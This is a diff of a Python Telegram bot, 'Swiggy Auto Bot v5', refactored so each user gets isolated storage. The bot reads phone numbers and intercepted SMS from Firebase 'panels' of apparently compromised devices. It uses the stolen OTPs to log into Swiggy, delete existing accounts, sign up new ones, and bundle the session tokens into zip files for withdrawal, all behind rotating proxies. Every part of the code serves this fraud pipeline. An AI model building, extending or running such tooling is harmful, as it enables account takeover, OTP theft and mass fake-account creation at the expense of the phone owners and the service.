@@ -1,8 +1,8 @@
 #!/usr/bin/env python3
-"""Swiggy Auto Bot v5 — Private DM Only Telegram UI + batch runner + TXT converter."""
+"""Swiggy Auto Bot v5 — Private DM Only Telegram UI + Per-User Isolated Storage + Batch Runner + TXT Converter."""
 from __future__ import annotations
-import asyncio, io, json, logging, os, re, sys, time, warnings, zipfile
-from typing import Any, Dict, List, Optional
+import asyncio, io, json, logging, os, re, shutil, sys, time, warnings, zipfile
+from typing import Any, Dict, List, Optional, Set
 
 sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
 
@@ -13,14 +13,12 @@ from telegram.ext import (Application, CommandHandler, MessageHandler,
 
 from core.helpers import (
     ADMIN_IDS, SIGNUP_NAME, SEND_CONCURRENCY, SMS_WAIT_TIMEOUT, PROGRESS_EDIT_EVERY,
-    PROXY_LIST, FIREBASE_CONF_FILE, ADMIN_CHAT_FILE, USERS_FILE,
-    DONE_PHONES, STALE_NUMBERS, active_sessions, _proxy_ctx,
-    load_done_phones, store_session_txt, ready_json_files, take_json_files, wipe_store,
-    _clean_phone, _short, _normalize_fb_url, canonical_session, session_json_text, _sticky_proxy,
+    FIREBASE_CONF_FILE, ADMIN_CHAT_FILE, USERS_FILE,
+    _proxy_ctx,
+    _clean_phone, _short, _normalize_fb_url, canonical_session, session_json_text,
     _collect_panels_from_text, fetch_clients, fetch_phone_from_messages, fetch_otp_from_firebase,
     request_otp, verify_otp, request_delete_otp, confirm_delete, signup_account, _ensure_token,
-    load_stale, mark_stale,
-    load_proxies_into_memory, proxy_add, proxy_remove, proxy_clear, proxy_list, mask_proxy,
+    mask_proxy,
 )
 
 warnings.filterwarnings("ignore", category=RuntimeWarning)
@@ -35,10 +33,17 @@ for noisy in ("httpx", "telegram", "aiohttp", "telegram.ext"):
 log = logging.getLogger("swiggy.bot")
 
 MAX_MSG = 3800
-batch_running = False
-batch_stop_requested = False
-batch_task: Optional[asyncio.Task] = None
-batch_snapshot: Dict[str, Any] = {}
+BASE_DATA_DIR = os.path.dirname(os.path.abspath(FIREBASE_CONF_FILE)) or "."
+USER_DATA_ROOT = os.path.join(BASE_DATA_DIR, "user_isolated_data")
+os.makedirs(USER_DATA_ROOT, exist_ok=True)
+
+# Per-user runtime states (100% isolated per uid)
+user_batch_running: Dict[int, bool] = {}
+user_batch_stop: Dict[int, bool] = {}
+user_batch_tasks: Dict[int, Optional[asyncio.Task]] = {}
+user_batch_snapshots: Dict[int, Dict[str, Any]] = {}
+user_active_sessions: Dict[int, Dict[str, Dict]] = {}
+
 bot_users: Dict[int, Dict] = {}
 _user_locks: Dict[int, asyncio.Lock] = {}
 _locks_guard = asyncio.Lock()
@@ -49,13 +54,192 @@ async def get_user_lock(chat_id: int) -> asyncio.Lock:
             _user_locks[chat_id] = asyncio.Lock()
         return _user_locks[chat_id]
 
-# ─── FIREBASE URLS ───
-def load_firebase_urls() -> List[str]:
-    if not os.path.isfile(FIREBASE_CONF_FILE): return []
+def _uid_dir(uid: int) -> str:
+    d = os.path.join(USER_DATA_ROOT, str(int(uid)))
+    os.makedirs(d, exist_ok=True)
+    return d
+
+def _uid_fb_file(uid: int) -> str:
+    return os.path.join(_uid_dir(uid), "firebase.json")
+
+def _uid_proxy_file(uid: int) -> str:
+    return os.path.join(_uid_dir(uid), "proxies.json")
+
+def _uid_stale_file(uid: int) -> str:
+    return os.path.join(_uid_dir(uid), "stale.json")
+
+def _uid_done_file(uid: int) -> str:
+    return os.path.join(_uid_dir(uid), "done_phones.json")
+
+def _uid_ready_dir(uid: int) -> str:
+    d = os.path.join(_uid_dir(uid), "ready_json")
+    os.makedirs(d, exist_ok=True)
+    return d
+
+def _uid_withdrawn_dir(uid: int) -> str:
+    d = os.path.join(_uid_dir(uid), "withdrawn_json")
+    os.makedirs(d, exist_ok=True)
+    return d
+
+# ─── PER-USER STALE & DONE PHONES ───
+def u_load_stale(uid: int) -> Set[str]:
+    path = _uid_stale_file(uid)
+    if not os.path.isfile(path):
+        return set()
     try:
-        with open(FIREBASE_CONF_FILE) as f:
+        with open(path) as f:
+            return set(str(x) for x in (json.load(f) or []))
+    except Exception:
+        return set()
+
+def u_mark_stale(uid: int, phone: str) -> None:
+    s = u_load_stale(uid)
+    s.add(str(phone))
+    try:
+        with open(_uid_stale_file(uid), "w") as f:
+            json.dump(sorted(s), f, indent=2)
+    except Exception:
+        pass
+
+def u_load_done_phones(uid: int) -> Set[str]:
+    path = _uid_done_file(uid)
+    if not os.path.isfile(path):
+        return set()
+    try:
+        with open(path) as f:
+            return set(str(x) for x in (json.load(f) or []))
+    except Exception:
+        return set()
+
+def u_mark_done_phone(uid: int, phone: str) -> None:
+    s = u_load_done_phones(uid)
+    s.add(str(phone))
+    try:
+        with open(_uid_done_file(uid), "w") as f:
+            json.dump(sorted(s), f, indent=2)
+    except Exception:
+        pass
+
+# ─── PER-USER JSON STORE & WITHDRAW ───
+def u_store_session_txt(uid: int, phone: str, txt: str) -> str:
+    rdir = _uid_ready_dir(uid)
+    path = os.path.join(rdir, f"{phone}.txt")
+    with open(path, "w", encoding="utf-8") as f:
+        f.write(phone + "\n" + txt.strip() + "\n")
+    u_mark_done_phone(uid, phone)
+    return path
+
+def u_ready_json_files(uid: int) -> List[str]:
+    rdir = _uid_ready_dir(uid)
+    return sorted(
+        os.path.join(rdir, fn)
+        for fn in os.listdir(rdir)
+        if os.path.isfile(os.path.join(rdir, fn))
+    )
+
+def u_take_json_files(uid: int, qty: int) -> List[str]:
+    files = u_ready_json_files(uid)[:qty]
+    wdir = _uid_withdrawn_dir(uid)
+    taken = []
+    for src in files:
+        dst = os.path.join(wdir, os.path.basename(src))
+        shutil.move(src, dst)
+        taken.append(dst)
+    return taken
+
+def u_wipe_store(uid: int) -> Dict[str, int]:
+    done_cnt = len(u_load_done_phones(uid))
+    ready_files = u_ready_json_files(uid)
+    wdir = _uid_withdrawn_dir(uid)
+    withdrawn_files = [
+        os.path.join(wdir, fn)
+        for fn in os.listdir(wdir)
+        if os.path.isfile(os.path.join(wdir, fn))
+    ]
+    for p in ready_files + withdrawn_files:
+        try:
+            os.remove(p)
+        except Exception:
+            pass
+    for fp in (_uid_done_file(uid), _uid_stale_file(uid)):
+        try:
+            if os.path.isfile(fp):
+                os.remove(fp)
+        except Exception:
+            pass
+    user_active_sessions.pop(uid, None)
+    return {
+        "numbers": done_cnt,
+        "ready": len(ready_files),
+        "withdrawn": len(withdrawn_files),
+    }
+
+# ─── PER-USER PROXIES ───
+def _normalize_proxy_line(raw: str) -> Optional[str]:
+    s = raw.strip()
+    if not s:
+        return None
+    if "://" in s:
+        return s
+    parts = s.split(":")
+    if len(parts) == 2 and parts[1].isdigit():
+        return f"http://{parts[0]}:{parts[1]}"
+    if len(parts) == 4 and parts[1].isdigit():
+        return f"http://{parts[2]}:{parts[3]}@{parts[0]}:{parts[1]}"
+    return None
+
+def u_proxy_list(uid: int) -> List[str]:
+    path = _uid_proxy_file(uid)
+    if not os.path.isfile(path):
+        return []
+    try:
+        with open(path) as f:
             data = json.load(f)
-        urls = data.get("urls") or ([] if data.get("url") else [data["url"]])
+        return [str(x) for x in (data or []) if x]
+    except Exception:
+        return []
+
+def _u_save_proxies(uid: int, plist: List[str]) -> None:
+    with open(_uid_proxy_file(uid), "w") as f:
+        json.dump(plist, f, indent=2)
+
+def u_proxy_add(uid: int, line: str):
+    norm = _normalize_proxy_line(line)
+    if not norm:
+        return False, "invalid format"
+    plist = u_proxy_list(uid)
+    if norm in plist:
+        return False, "already exists"
+    plist.append(norm)
+    _u_save_proxies(uid, plist)
+    return True, norm
+
+def u_proxy_remove(uid: int, idx: int):
+    plist = u_proxy_list(uid)
+    if 0 <= idx < len(plist):
+        removed = plist.pop(idx)
+        _u_save_proxies(uid, plist)
+        return True, removed
+    return False, "invalid index"
+
+def u_proxy_clear(uid: int) -> None:
+    _u_save_proxies(uid, [])
+
+def u_sticky_proxy(uid: int, phone: str) -> str:
+    plist = u_proxy_list(uid)
+    if not plist:
+        return ""
+    h = sum(ord(c) for c in str(phone))
+    return plist[h % len(plist)]
+
+# ─── PER-USER FIREBASE URLS ───
+def load_firebase_urls(uid: int) -> List[str]:
+    path = _uid_fb_file(uid)
+    if not os.path.isfile(path): return []
+    try:
+        with open(path) as f:
+            data = json.load(f)
+        urls = data.get("urls") or ([] if not data.get("url") else [data["url"]])
         out = []
         for u in urls:
             if not u: continue
@@ -71,22 +255,22 @@ def load_firebase_urls() -> List[str]:
     except Exception:
         return []
 
-def save_firebase_urls(urls: List[str]) -> None:
-    with open(FIREBASE_CONF_FILE, "w") as f:
+def save_firebase_urls(uid: int, urls: List[str]) -> None:
+    with open(_uid_fb_file(uid), "w") as f:
         json.dump({"urls": [u.strip().rstrip("/") for u in urls]}, f, indent=2)
 
-def add_firebase_url(url: str) -> List[str]:
-    urls = load_firebase_urls()
+def add_firebase_url(uid: int, url: str) -> List[str]:
+    urls = load_firebase_urls(uid)
     try: url = _normalize_fb_url(url)
     except Exception:
         url = url.strip().rstrip("/")
         if url.endswith(".firebaseio"): url += ".com"
     if url and url not in urls:
-        urls.append(url); save_firebase_urls(urls)
+        urls.append(url); save_firebase_urls(uid, urls)
     return urls
 
-def clear_firebase_urls() -> None:
-    save_firebase_urls([])
+def clear_firebase_urls(uid: int) -> None:
+    save_firebase_urls(uid, [])
 
 # ─── BOT USERS (PRIVATE DM ACCESS ONLY) ───
 def load_bot_users() -> None:
@@ -127,6 +311,7 @@ def grant_bot_access(target_uid: int) -> Dict:
     })
     bot_users[uid] = rec
     save_bot_users()
+    _uid_dir(uid)
     return rec
 
 def revoke_bot_access(target_uid: int) -> bool:
@@ -147,6 +332,7 @@ def register_user(user) -> Dict:
                 "banned": False})
     bot_users[uid] = rec
     save_bot_users()
+    _uid_dir(uid)
     return rec
 
 def save_admin_chat(chat_id: int) -> None:
@@ -218,12 +404,12 @@ class Progress:
             else: await _send_long_bot(self.bot, self.chat_id, text)
         except Exception: await _send_long_bot(self.bot, self.chat_id, text)
 
-# ─── CHECK → DELETE ───
-async def check_and_delete_one(fb_url: str, client_id: str, phone: str, panel_idx: int) -> Dict:
-    prefix = f"[P{panel_idx}] {phone}"
-    _proxy_ctx.set(_sticky_proxy(phone) or "")
+# ─── CHECK → DELETE (PER USER) ───
+async def check_and_delete_one(uid: int, fb_url: str, client_id: str, phone: str, panel_idx: int) -> Dict:
+    prefix = f"[U{uid}|P{panel_idx}] {phone}"
+    _proxy_ctx.set(u_sticky_proxy(uid, phone) or "")
     result = {"mobile": phone, "status": "fail", "reason": "", "deleted": False, "session": None}
-    if phone in STALE_NUMBERS:
+    if phone in u_load_stale(uid):
         result["reason"] = "stale_blacklist"; log.info(f"{prefix} stale blacklist — skip"); return result
     try: sdata = await request_otp(phone)
     except Exception as exc: sdata = {"ok": False, "msg": str(exc)[:80]}
@@ -240,7 +426,7 @@ async def check_and_delete_one(fb_url: str, client_id: str, phone: str, panel_id
     if not v.get("ok") or not (v.get("session") or {}).get("token"):
         err = v.get("msg", "verify_fail")
         if err in ("no_token", "stale_session"):
-            result["reason"] = "stale_or_deleted"; mark_stale(phone)
+            result["reason"] = "stale_or_deleted"; u_mark_stale(uid, phone)
             log.info(f"{prefix} stale/deleted — blacklist")
         else:
             result["reason"] = f"verify_fail: {err}"; log.info(f"{prefix} verify fail: {err}")
@@ -252,7 +438,7 @@ async def check_and_delete_one(fb_url: str, client_id: str, phone: str, panel_id
     if not d.get("ok"):
         sc = d.get("statusCode")
         if sc == 999:
-            result["reason"] = "stale_session"; mark_stale(phone); log.info(f"{prefix} session expired — blacklist")
+            result["reason"] = "stale_session"; u_mark_stale(uid, phone); log.info(f"{prefix} session expired — blacklist")
         elif sc == 24:
             result["reason"] = "not_registered"; result["status"] = "success"; log.info(f"{prefix} not registered")
         else:
@@ -267,17 +453,17 @@ async def check_and_delete_one(fb_url: str, client_id: str, phone: str, panel_id
     d2 = await confirm_delete(session, del_otp)
     if not d2.get("ok"):
         sc = d2.get("statusCode")
-        if sc == 999: result["reason"] = "stale_session"; mark_stale(phone)
+        if sc == 999: result["reason"] = "stale_session"; u_mark_stale(uid, phone)
         else: result["reason"] = f"delete_fail: sc={sc}"
         log.info(f"{prefix} delete fail: sc={sc}"); return result
     result["deleted"] = True; result["status"] = "success"
     log.info(f"{prefix} DELETED (archived)")
     return result
 
-# ─── SIGNUP ───
-async def signup_one(fb_url: str, client_id: str, phone: str, panel_idx: int, was_deleted: bool = False) -> Dict:
-    prefix = f"[S{panel_idx}] {phone}"
-    _proxy_ctx.set(_sticky_proxy(phone) or "")
+# ─── SIGNUP (PER USER) ───
+async def signup_one(uid: int, fb_url: str, client_id: str, phone: str, panel_idx: int, was_deleted: bool = False) -> Dict:
+    prefix = f"[U{uid}|S{panel_idx}] {phone}"
+    _proxy_ctx.set(u_sticky_proxy(uid, phone) or "")
     result = {"mobile": phone, "status": "fail", "reason": "", "session": None}
     try: sdata = await request_otp(phone)
     except Exception as exc: sdata = {"ok": False, "msg": str(exc)[:80]}
@@ -318,8 +504,8 @@ async def signup_one(fb_url: str, client_id: str, phone: str, panel_idx: int, wa
     result["status"] = "success"; result["session"] = session
     return result
 
-async def _push_json(bot, chat_id: int, phone: str, txt: str) -> str:
-    path = store_session_txt(phone, txt)
+async def _push_json(bot, uid: int, chat_id: int, phone: str, txt: str) -> str:
+    path = u_store_session_txt(uid, phone, txt)
     bio = io.BytesIO((phone + "\n" + txt.strip() + "\n").encode("utf-8"))
     bio.name = f"{phone}.txt"
     try:
@@ -328,12 +514,12 @@ async def _push_json(bot, chat_id: int, phone: str, txt: str) -> str:
         log.warning(f"send json {phone}: {e}")
     return path
 
-# ─── PANEL DRIVER ───
-async def process_panel(fb_url: str, panel_idx: int, total_panels: int, bot, chat_id: int) -> Dict[str, int]:
+# ─── PANEL DRIVER (PER USER) ───
+async def process_panel(uid: int, fb_url: str, panel_idx: int, total_panels: int, bot, chat_id: int) -> Dict[str, int]:
     counts = {"checked": 0, "deleted": 0, "signed_up": 0, "failed": 0, "stale": 0}
     clients = await fetch_clients(fb_url)
     if not clients:
-        log.info(f"[panel {panel_idx}] no online devices"); return counts
+        log.info(f"[U{uid}|panel {panel_idx}] no online devices"); return counts
     devs: List[Dict] = []
     for c in clients:
         phone = c.get("phone")
@@ -341,11 +527,11 @@ async def process_panel(fb_url: str, panel_idx: int, total_panels: int, bot, cha
         clean = _clean_phone(phone) if phone else None
         if clean: devs.append({"client_id": c["id"], "phone": clean, "fb_url": fb_url})
     if not devs:
-        log.info(f"[panel {panel_idx}] no valid phones"); return counts
+        log.info(f"[U{uid}|panel {panel_idx}] no valid phones"); return counts
     sem = asyncio.Semaphore(max(1, SEND_CONCURRENCY))
     async def _check(dev):
         async with sem:
-            try: return await check_and_delete_one(dev["fb_url"], dev["client_id"], dev["phone"], panel_idx)
+            try: return await check_and_delete_one(uid, dev["fb_url"], dev["client_id"], dev["phone"], panel_idx)
             except Exception as exc:
                 return {"mobile": dev["phone"], "status": "fail", "reason": f"exc:{str(exc)[:60]}", "deleted": False, "session": None}
     check_results = await asyncio.gather(*(_check(d) for d in devs))
@@ -365,10 +551,11 @@ async def process_panel(fb_url: str, panel_idx: int, total_panels: int, bot, cha
         async with sem:
             try:
                 cid = next((d["client_id"] for d in devs if d["phone"] == r["mobile"]), None)
-                return await signup_one(fb_url, cid, r["mobile"], panel_idx, r.get("deleted", False))
+                return await signup_one(uid, fb_url, cid, r["mobile"], panel_idx, r.get("deleted", False))
             except Exception as exc:
                 return {"mobile": r["mobile"], "status": "fail", "reason": f"exc:{str(exc)[:60]}", "session": None}
     signup_results = await asyncio.gather(*(_signup(r) for r in survivors))
+    usess = user_active_sessions.setdefault(uid, {})
     for sr in signup_results:
         if sr.get("status") in ("success", "partial"):
             counts["signed_up"] += 1
@@ -376,65 +563,66 @@ async def process_panel(fb_url: str, panel_idx: int, total_panels: int, bot, cha
             if sess:
                 canon = canonical_session(sess)
                 if not canon["mobile"]: canon["mobile"] = sr.get("mobile", "")
-                active_sessions[canon["mobile"]] = canon
+                usess[canon["mobile"]] = canon
                 txt = session_json_text(canon)
-                try: await _push_json(bot, chat_id, canon["mobile"], txt)
+                try: await _push_json(bot, uid, chat_id, canon["mobile"], txt)
                 except Exception: pass
         else: counts["failed"] += 1
     return counts
 
-# ─── BATCH RUNNER ───
-async def run_batch(app: Application, chat_id: int):
-    global batch_running, batch_stop_requested, batch_snapshot
+# ─── BATCH RUNNER (PER USER) ───
+async def run_batch(app: Application, uid: int, chat_id: int):
     if not chat_id:
-        batch_running = False; return
-    batch_stop_requested = False
-    load_done_phones(); load_stale()
-    batch_snapshot = {"checked": 0, "deleted": 0, "signed_up": 0, "failed": 0, "stale": 0}
+        user_batch_running[uid] = False; return
+    user_batch_stop[uid] = False
+    snap = {"checked": 0, "deleted": 0, "signed_up": 0, "failed": 0, "stale": 0}
+    user_batch_snapshots[uid] = snap
     progress: Optional[Progress] = None
     async def say(text: str, reply_markup=None):
         await _send_long_bot(app.bot, chat_id, text, reply_markup=reply_markup)
     try:
-        fb_urls = load_firebase_urls()
+        fb_urls = load_firebase_urls(uid)
         if not fb_urls:
-            await say("❌ No Firebase set. Tap ➕ Add Firebase.", reply_markup=main_keyboard(chat_id)); return
+            await say("❌ No Firebase set. Tap ➕ Add Firebase.", reply_markup=main_keyboard(uid)); return
         progress = Progress(app.bot, chat_id)
         await progress.start("🔥 *FIREBASE LIVE*\n━━━━━━━━━━━━━━━━\n🔄 Starting…")
         for i, fb_url in enumerate(fb_urls, 1):
-            if batch_stop_requested: break
+            if user_batch_stop.get(uid): break
             await progress.update(
                 f"🔥 *FIREBASE LIVE*\n━━━━━━━━━━━━━━━━\n"
                 f"📱 Panel {i}/{len(fb_urls)}\n"
-                f"   checked: {batch_snapshot['checked']}\n"
-                f"   deleted: {batch_snapshot['deleted']}\n"
-                f"   signed_up: {batch_snapshot['signed_up']}\n"
-                f"   failed: {batch_snapshot['failed']}\n"
-                f"   stale: {batch_snapshot['stale']}", force=True)
-            try: c = await process_panel(fb_url, i, len(fb_urls), app.bot, chat_id)
+                f"   checked: {snap['checked']}\n"
+                f"   deleted: {snap['deleted']}\n"
+                f"   signed_up: {snap['signed_up']}\n"
+                f"   failed: {snap['failed']}\n"
+                f"   stale: {snap['stale']}", force=True)
+            try: c = await process_panel(uid, fb_url, i, len(fb_urls), app.bot, chat_id)
             except Exception as exc:
-                log.exception(f"panel {i} crashed: {exc}"); c = {}
-            for k in batch_snapshot: batch_snapshot[k] += int(c.get(k, 0) or 0)
+                log.exception(f"[U{uid}] panel {i} crashed: {exc}"); c = {}
+            for k in snap: snap[k] += int(c.get(k, 0) or 0)
         report = (
-            ("🛑 *Batch stopped*" if batch_stop_requested else "🏁 *Batch complete*") + "\n\n"
-            f"Checked  : {batch_snapshot['checked']}\n"
-            f"Deleted  : {batch_snapshot['deleted']}\n"
-            f"Signed up: {batch_snapshot['signed_up']}\n"
-            f"Failed   : {batch_snapshot['failed']}\n"
-            f"Stale    : {batch_snapshot['stale']}")
+            ("🛑 *Batch stopped*" if user_batch_stop.get(uid) else "🏁 *Batch complete*") + "\n\n"
+            f"Checked  : {snap['checked']}\n"
+            f"Deleted  : {snap['deleted']}\n"
+            f"Signed up: {snap['signed_up']}\n"
+            f"Failed   : {snap['failed']}\n"
+            f"Stale    : {snap['stale']}")
         if progress: await progress.finish(report)
-        else: await say(report, reply_markup=main_keyboard(chat_id))
+        else: await say(report, reply_markup=main_keyboard(uid))
     except asyncio.CancelledError:
         try:
             if progress: await progress.finish("🛑 Batch cancelled.")
         except Exception: pass
         raise
     except Exception as e:
-        log.exception("batch error")
-        try: await say(f"❌ Batch error: {e}", reply_markup=main_keyboard(chat_id))
+        log.exception(f"[U{uid}] batch error")
+        try: await say(f"❌ Batch error: {e}", reply_markup=main_keyboard(uid))
         except Exception: pass
     finally:
-        batch_running = False; batch_stop_requested = False; batch_snapshot.clear()
-        log.info("batch done")
+        user_batch_running[uid] = False
+        user_batch_stop[uid] = False
+        user_batch_snapshots.pop(uid, None)
+        log.info(f"[U{uid}] batch done")
 
 # ─── UI ───
 def main_keyboard(uid: int = 0) -> ReplyKeyboardMarkup:
@@ -455,7 +643,7 @@ def running_keyboard() -> ReplyKeyboardMarkup:
 def admin_keyboard() -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup([
         [InlineKeyboardButton("👥 Manage Access Users", callback_data="adm:users")],
-        [InlineKeyboardButton("🔥 Clear ALL Firebase", callback_data="adm:clear_fb")],
+        [InlineKeyboardButton("🔥 Clear MY Firebase", callback_data="adm:clear_fb")],
         [InlineKeyboardButton("◀️ Close", callback_data="adm:close")],
     ])
 
@@ -473,19 +661,19 @@ async def start_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if is_admin(user.id):
         save_admin_chat(chat_id)
     register_user(user)
-    urls = load_firebase_urls()
+    urls = load_firebase_urls(user.id)
+    plist = u_proxy_list(user.id)
     fb_line = "\n".join(f"• `{_short(u)}`" for u in urls) if urls else "• _none_"
     await update.message.reply_text(
         f"🌙 *Swiggy Auto Bot v5 (Firebase Delete → Signup)*\n\n"
         f"*Firebases:* {len(urls)}\n{fb_line}\n"
-        f"*Proxies:* {len(PROXY_LIST)}\n"
+        f"*Proxies:* {len(plist)}\n"
         f"*Signup name:* `{SIGNUP_NAME}`\n\n"
         f"*Firebase AUTO*\nAdd FB → Run Batch → login → delete → signup → JSON\n\n"
         f"*Manual*\nNumber → OTP → Instant JSON file",
         parse_mode="Markdown", reply_markup=main_keyboard(user.id))
 
 async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    global batch_running, batch_task, batch_stop_requested
     if update.effective_chat.type != "private":
         return
     chat_id = update.effective_chat.id
@@ -495,7 +683,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
 
     text = (update.message.text or "").strip()
-    # Clear convert mode if another menu button is tapped
     if text != "📄 Convert to TXT":
         context.user_data.pop("awaiting_txt_convert", None)
     if text != "➕ Add Admin":
@@ -531,25 +718,25 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             f"🛠 *Admin Panel*\n"
             f"Owner ID: `{', '.join(str(a) for a in sorted(ADMIN_IDS))}`\n"
             f"Added Users: *{len(extra_users)}*\n"
-            f"Mode: *Private DM Only*",
+            f"Mode: *Private DM Only (100% Isolated Data)*",
             parse_mode="Markdown", reply_markup=admin_keyboard())
         return
     if text == "➕ Add Firebase":
         await update.message.reply_text("➕ Send Realtime DB URL(s) — space/newline separated.\nAny format works: `myproject`, `https://x.firebaseio.com`, region URLs, or sref links.", parse_mode="Markdown")
         context.user_data["awaiting_fb_add"] = True; return
     if text == "📋 List Firebase":
-        urls = load_firebase_urls()
+        urls = load_firebase_urls(uid)
         if not urls: await update.message.reply_text("📋 None configured."); return
         lines = [f"📋 *{len(urls)} Firebase(s):*", ""] + [f"{i}. `{u}`" for i, u in enumerate(urls, 1)]
         await _send_long_msg(update.message, "\n".join(lines)); return
     if text == "➖ Remove Firebase":
-        urls = load_firebase_urls()
+        urls = load_firebase_urls(uid)
         if not urls: await update.message.reply_text("❌ Nothing to remove."); return
         rows = [[InlineKeyboardButton(f"❌ {_short(u)}", callback_data=f"fb_del:{i}")] for i, u in enumerate(urls)]
         rows.append([InlineKeyboardButton("🗑 Remove ALL", callback_data="fb_del_all")])
         await update.message.reply_text("Pick to remove:", reply_markup=InlineKeyboardMarkup(rows)); return
     if text == "🌐 Proxies":
-        plist = proxy_list()
+        plist = u_proxy_list(uid)
         lines = [f"🌐 *Proxies:* {len(plist)}"]
         if plist:
             for i, p in enumerate(plist[:20], 1): lines.append(f"{i}. `{mask_proxy(p)}`")
@@ -562,19 +749,21 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         ])
         await update.message.reply_text("\n".join(lines), parse_mode="Markdown", reply_markup=kb); return
     if text == "🛑 Stop Batch":
-        if not batch_running and (batch_task is None or batch_task.done()):
+        btask = user_batch_tasks.get(uid)
+        if not user_batch_running.get(uid) and (btask is None or btask.done()):
             await update.message.reply_text("ℹ️ No batch is running.", reply_markup=main_keyboard(uid)); return
-        batch_stop_requested = True
-        if batch_task is not None and not batch_task.done(): batch_task.cancel()
+        user_batch_stop[uid] = True
+        if btask is not None and not btask.done(): btask.cancel()
         await update.message.reply_text("🛑 Batch stop ho gaya.", reply_markup=main_keyboard(uid)); return
     if text == "🚀 Run Batch":
-        if batch_running:
+        if user_batch_running.get(uid):
             await update.message.reply_text("⏳ Batch already running. Tap *🛑 Stop Batch* to stop.",
                                             parse_mode="Markdown", reply_markup=running_keyboard()); return
-        if not load_firebase_urls():
+        if not load_firebase_urls(uid):
             await update.message.reply_text("❌ Add a Firebase first."); return
-        batch_running = True; batch_stop_requested = False
-        batch_task = asyncio.create_task(run_batch(context.application, chat_id))
+        user_batch_running[uid] = True
+        user_batch_stop[uid] = False
+        user_batch_tasks[uid] = asyncio.create_task(run_batch(context.application, uid, chat_id))
         await update.message.reply_text("🚀 Firebase batch started…\nTap *🛑 Stop Batch* anytime to stop and get report.",
                                         parse_mode="Markdown", reply_markup=running_keyboard()); return
     if text == "✍️ Manual":
@@ -584,22 +773,26 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             "Kripya apna **10-digit mobile number** yahan bhejein (jaise: `9876543210`):",
             parse_mode="Markdown"); return
     if text == "📊 Status":
-        urls = load_firebase_urls()
-        lines = ["📊 *Status*", f"Running : *{'Yes' if batch_running else 'No'}*",
-                 f"FBs     : *{len(urls)}*", f"Sessions: *{len(active_sessions)}*",
-                 f"Proxies : *{len(PROXY_LIST)}*", f"Stale   : *{len(STALE_NUMBERS)}*"]
-        if active_sessions:
+        urls = load_firebase_urls(uid)
+        usess = user_active_sessions.get(uid) or {}
+        plist = u_proxy_list(uid)
+        stale_cnt = len(u_load_stale(uid))
+        lines = ["📊 *Status*", f"Running : *{'Yes' if user_batch_running.get(uid) else 'No'}*",
+                 f"FBs     : *{len(urls)}*", f"Sessions: *{len(usess)}*",
+                 f"Proxies : *{len(plist)}*", f"Stale   : *{stale_cnt}*"]
+        if usess:
             lines.append(""); lines.append("✅ *Logged:*")
-            for p in sorted(active_sessions.keys())[:20]: lines.append(f"• `{p}`")
+            for p in sorted(usess.keys())[:20]: lines.append(f"• `{p}`")
         await _send_long_msg(update.message, "\n".join(lines), reply_markup=main_keyboard(uid)); return
     if text == "📤 Withdraw":
-        stock = len(ready_json_files()); context.user_data["await_withdraw"] = True
+        stock = len(u_ready_json_files(uid)); context.user_data["await_withdraw"] = True
         await update.message.reply_text(f"📦 Store ready: *{stock}* JSON\nKitne withdraw karne hain? Number bhejo.\n/cancel",
                                         parse_mode="Markdown", reply_markup=main_keyboard(uid)); return
     if text == "🚪 Reset":
-        if batch_task is not None and not batch_task.done():
-            batch_stop_requested = True; batch_task.cancel()
-        batch_running = False; context.user_data.clear(); wiped = wipe_store()
+        btask = user_batch_tasks.get(uid)
+        if btask is not None and not btask.done():
+            user_batch_stop[uid] = True; btask.cancel()
+        user_batch_running[uid] = False; context.user_data.clear(); wiped = u_wipe_store(uid)
         await update.message.reply_text(
             "✅ *Reset done*\n" f"Used numbers: `{wiped['numbers']}`\n"
             f"Ready JSON: `{wiped['ready']}`\n" f"Withdrawn JSON: `{wiped['withdrawn']}`\n"
@@ -688,7 +881,7 @@ async def free_text_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await update.message.reply_text(
             f"✅ *एक्सेस दे दिया गया!*\n━━━━━━━━━━━━━━━━━━━━━━\n"
             f"🆔 User ID: `{target_uid}`\n"
-            f"अब यह यूज़र आपके बॉट को इस्तेमाल कर सकता है।",
+            f"अब यह यूज़र आपके बॉट को इस्तेमाल कर सकता है। इसका पूरा डेटा 100% अलग रहेगा।",
             parse_mode="Markdown", reply_markup=main_keyboard(uid))
         return
 
@@ -710,9 +903,9 @@ async def free_text_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         for line in txt.splitlines():
             line = line.strip()
             if not line: continue
-            ok, msg = proxy_add(line)
+            ok, msg = u_proxy_add(uid, line)
             (added if ok else errors).append(msg if ok else f"{line[:40]}: {msg}")
-        context.user_data.pop("awaiting_proxy_add", None); plist = proxy_list()
+        context.user_data.pop("awaiting_proxy_add", None); plist = u_proxy_list(uid)
         body = []
         if added:
             body.append(f"✅ *Added {len(added)}:*"); body += [f"• `{mask_proxy(a)}`" for a in added]
@@ -724,37 +917,37 @@ async def free_text_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         if txt.lower() in ("/cancel", "cancel"):
             context.user_data.pop("await_withdraw", None)
             await update.message.reply_text("Cancelled.", reply_markup=main_keyboard(uid)); return
-        digits = re.sub(r"\D", "", txt); stock = len(ready_json_files())
+        digits = re.sub(r"\D", "", txt); stock = len(u_ready_json_files(uid))
         if not digits: await update.message.reply_text(f"Number bhejo. Stock {stock}."); return
         qty = int(digits)
         if qty < 1 or qty > stock: await update.message.reply_text(f"Stock {stock}. 1 se {stock} tak bhejo."); return
-        context.user_data.pop("await_withdraw", None); files = take_json_files(qty)
+        context.user_data.pop("await_withdraw", None); files = u_take_json_files(uid, qty)
         bio = io.BytesIO()
         with zipfile.ZipFile(bio, "w", zipfile.ZIP_DEFLATED) as zf:
             for path in files: zf.write(path, arcname=os.path.basename(path))
         bio.seek(0)
         bio.name = f"{uid}_{qty}.zip"
         await update.message.reply_document(document=bio, filename=bio.name,
-                                            caption=f"Withdrew {qty}. Left {len(ready_json_files())}."); return
+                                            caption=f"Withdrew {qty}. Left {len(u_ready_json_files(uid))}."); return
     if context.user_data.get("awaiting_fb_add"):
